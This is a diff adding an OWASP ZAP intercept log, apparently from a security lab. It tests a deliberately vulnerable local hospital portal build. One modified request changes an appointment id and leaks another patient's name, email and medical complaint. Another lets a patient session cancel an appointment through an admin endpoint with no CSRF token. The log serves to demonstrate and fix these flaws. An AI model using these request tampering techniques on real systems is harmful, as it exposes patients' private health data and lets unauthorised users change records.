@@ -1,0 +1,58 @@
+==============================================================================
+OWASP ZAP 2.17.1 - intercept and modify (raw request/response through ZAP)
+Target: the VULNERABLE build of the Nile Care Hospital portal at 127.0.0.1:5000
+Signed in as the patient 'omar'. ZAP is the intercepting proxy on 127.0.0.1:8090.
+==============================================================================
+
+[A] ORIGINAL request (Omar's own appointment, id=1)
+------------------------------------------------------------------------------
+GET http://127.0.0.1:5000/appointment/1 HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=eyJuYW1lIjoiT21hciBSZWR3YW4iLCJyb2xlIjoicGF0aWVudCIsInVpZCI6Mn0.axD_5Q.HkOXrSqFX4qPP4Am-F5iSOIV4Fs
+Connection: close
+------------------------------------------------------------------------------
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.10.12
+Date: Thu, 03 Dec 2026 05:37:10 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 1427
+Vary: Cookie
+Connection: close
+[body check] 'Omar Redwan' in response: YES
+
+[B] MODIFIED request (only the id changed: 1 -> 3, same session cookie)
+------------------------------------------------------------------------------
+GET http://127.0.0.1:5000/appointment/3 HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=eyJuYW1lIjoiT21hciBSZWR3YW4iLCJyb2xlIjoicGF0aWVudCIsInVpZCI6Mn0.axD_5Q.HkOXrSqFX4qPP4Am-F5iSOIV4Fs
+Connection: close
+------------------------------------------------------------------------------
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.10.12
+Date: Thu, 03 Dec 2026 05:37:10 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 1434
+Vary: Cookie
+Connection: close
+    leaked in response body: Sara Hassan                      YES
+    leaked in response body: sara.hassan@example.com          YES
+    leaked in response body: Knee pain after running          YES
+
+[C] MODIFIED request (patient session calling the staff-only endpoint, no CSRF token)
+------------------------------------------------------------------------------
+POST http://127.0.0.1:5000/admin/appointment/3/status HTTP/1.1
+Host: 127.0.0.1:5000
+Cookie: session=eyJuYW1lIjoiT21hciBSZWR3YW4iLCJyb2xlIjoicGF0aWVudCIsInVpZCI6Mn0.axD_5Q.HkOXrSqFX4qPP4Am-F5iSOIV4Fs
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 16
+Connection: close
+
+status=cancelled
+------------------------------------------------------------------------------
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.10.12
+Date: Thu, 03 Dec 2026 05:37:10 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 225
+Location: /admin/appointments
+Connection: close
